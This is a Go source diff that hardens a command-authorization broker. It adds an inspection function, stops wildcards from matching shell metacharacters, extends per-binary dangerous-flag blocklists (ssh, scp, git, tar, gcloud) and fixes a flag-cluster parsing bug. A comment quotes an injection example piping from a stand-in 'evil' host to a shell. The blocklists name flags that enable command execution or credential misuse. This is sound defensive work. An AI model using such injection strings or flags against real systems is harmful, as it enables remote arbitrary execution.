@@ -79,8 +79,26 @@ func Match(pattern string, argv []string) bool {
 	return true
 }
 
-// tokenMatch matches ONE pattern token against ONE argv token. A `*` matches
-// any run of non-space characters WITHIN the token but cannot cross the token
+// Inspect is the truthful `cap test` side: it runs the SAME static checks the
+// broker applies (mint validation + the flag blocklist + the whole-argv match),
+// so the inspectable answer can't be looser than the enforcer. Drift + the live
+// factor are runtime-only and not modelled here.
+func Inspect(pattern string, argv []string) (bool, string) {
+	if err := ValidatePattern(pattern); err != nil {
+		return false, "pattern would not mint: " + err.Error()
+	}
+	if f := blockedFlag(argv); f != "" {
+		return false, "blocked flag " + f + " for " + binaryName(argv)
+	}
+	if !Match(pattern, argv) {
+		return false, "argv does not match the pattern (whole-argv)"
+	}
+	return true, "authorized (mints, no blocked flag, whole-argv match)"
+}
+
+// tokenMatch matches ONE pattern token against ONE argv token. A `*` matches a
+// run of characters WITHIN the token (never whitespace or a shell chaining/
+// substitution metacharacter -- see the guard below) and cannot cross the token
 // boundary (there is no cross-token wildcard in a marshalled argv). A pattern
 // token that is a bare flag prefix ("-", "--...") requires the argv token to
 // equal it exactly UNLESS the pattern itself contains the wildcard -- so a
@@ -88,6 +106,15 @@ func Match(pattern string, argv []string) bool {
 func tokenMatch(pat, tok string) bool {
 	if !strings.Contains(pat, "*") {
 		return pat == tok
+	}
+	// A wildcard must not swallow whitespace or shell chaining/substitution
+	// metacharacters -- otherwise `ssh host ls*` matches `ls; curl evil|sh`,
+	// turning a scoped grant into remote arbitrary exec (audit 2026-09-11). The
+	// broker execs argv without a LOCAL shell, so this guards the REMOTE-shell
+	// case (ssh); it is a safe universal narrowing (an argv token rarely holds
+	// these) applied here rather than per-binary.
+	if strings.ContainsAny(tok, " \t\n\r;|&$`") {
+		return false
 	}
 	// Glob within the token. Split on '*' and walk the fixed segments; a flag
 	// (leading '-') with a wildcard is allowed only when the pattern's fixed
@@ -137,8 +164,8 @@ var dangerousFlags = map[string][]string{
 	"gcloud": {"--impersonate-service-account", "--account", "--configuration", "--key-file", "--access-token-file", "--credential-file-override"},
 	"git":    {"-c", "--config-env", "--exec", "--receive-pack", "--upload-pack", "-C", "--git-dir", "--work-tree", "--exec-path"},
 	"ssh":    {"-o", "-F", "-e", "-i", "-J", "-W", "-L", "-R", "-D", "-t", "-S"},
-	"scp":    {"-o", "-F", "-i", "-S"},
-	"sftp":   {"-o", "-F", "-i", "-S"},
+	"scp":    {"-o", "-F", "-i", "-S", "-D"},
+	"sftp":   {"-o", "-F", "-i", "-S", "-D"},
 	"rsync":  {"--rsync-path", "-e", "--rsh"},
 	"tar":    {"--use-compress-program", "--to-command", "-I", "--checkpoint-action"},
 }
@@ -163,8 +190,13 @@ func ValidatePattern(pattern string) error {
 		return fmt.Errorf("cap pattern binary %q is not brokerable in phase 1 (no vetted flag blocklist)", toks[0])
 	}
 	for _, tk := range toks[1:] {
-		if tk == "*" {
-			return errors.New("a bare '*' argument is too broad; pin the token or use an in-token wildcard (prefix*)")
+		if tk != "" && strings.Trim(tk, "*") == "" {
+			return errors.New("an all-wildcard argument (* / **) is too broad; pin a fixed prefix (prefix*)")
+		}
+		// A wildcarded git refspec (contains ':') can reach an unintended ref
+		// (feat/* -> feat/x:refs/heads/main under a "feature branches" grant).
+		if toks[0] == "git" && strings.Contains(tk, "*") && strings.Contains(tk, ":") {
+			return errors.New("a wildcard git refspec (contains ':') is too broad; pin the destination ref")
 		}
 	}
 	return nil
@@ -187,8 +219,22 @@ func binaryName(argv []string) string {
 // naive `==`/`=value` check: exact (-o), --flag=value, attached SHORT value
 // (-i/tmp/key, -oProxyCommand=...), and long-flag ABBREVIATIONS the tool would
 // accept (--endpoint for --endpoint-url; git/aws resolve unique prefixes).
+// valueShortFlags maps a binary to the SHORT option letters that consume a
+// value. In a combined cluster (-ldeploy), everything after such a letter is
+// its value, not more flags -- so the walk must stop there, else a letter in
+// the VALUE ("deploy" -> 'e') false-hits a blocked flag (-e) and denies a legit
+// grant (the "dead grant" class, audit 2026-09-11).
+var valueShortFlags = map[string]string{
+	"ssh":  "bcDeEFiIJLlmOopQRSWw",
+	"scp":  "cFiloPS",
+	"sftp": "BbcDiJlOoPRSs",
+	"git":  "C",
+	"tar":  "bfCIXT",
+}
+
 func blockedFlag(argv []string) string {
-	bad := dangerousFlags[binaryName(argv)]
+	bn := binaryName(argv)
+	bad := dangerousFlags[bn]
 	if bad == nil {
 		return ""
 	}
@@ -196,7 +242,7 @@ func blockedFlag(argv []string) string {
 		if !strings.HasPrefix(tok, "-") || tok == "-" {
 			continue
 		}
-		if f := flagInToken(tok, bad); f != "" {
+		if f := flagInToken(tok, bad, valueShortFlags[bn]); f != "" {
 			return f
 		}
 	}
@@ -208,7 +254,9 @@ func blockedFlag(argv []string) string {
 // exact (-o, --endpoint-url), =value, attached short (-i/tmp/key,
 // -oProxyCommand=x), long ABBREVIATION (--endpoint ~ --endpoint-url), and
 // COMBINED short clusters (-vi/tmp/key, -4i..., -ae sh -- getopt clustering).
-func flagInToken(tok string, bad []string) string {
+// valued is the binary's value-taking short letters; the cluster walk stops at
+// the first one so its value can't false-hit.
+func flagInToken(tok string, bad []string, valued string) string {
 	if strings.HasPrefix(tok, "--") {
 		head := tok
 		if i := strings.Index(tok, "="); i >= 0 {
@@ -225,8 +273,8 @@ func flagInToken(tok string, bad []string) string {
 		return ""
 	}
 	// Single '-' short-flag cluster: walk the leading option letters (a digit is
-	// itself a non-value option, e.g. ssh -4), stopping at the first value char
-	// ('/', '=', '.', ...) so a blocked flag's VALUE can't cause a false hit.
+	// itself a non-value option, e.g. ssh -4), stopping at a non-letter value
+	// char OR the first value-taking option letter (the rest is its value).
 	for i := 1; i < len(tok); i++ {
 		c := tok[i]
 		if c >= '0' && c <= '9' {
@@ -239,6 +287,9 @@ func flagInToken(tok string, bad []string) string {
 			if len(f) == 2 && f[0] == '-' && f[1] == c {
 				return f
 			}
+		}
+		if strings.IndexByte(valued, c) >= 0 {
+			break // this option takes a value; the remainder of the cluster is it
 		}
 	}
 	return ""
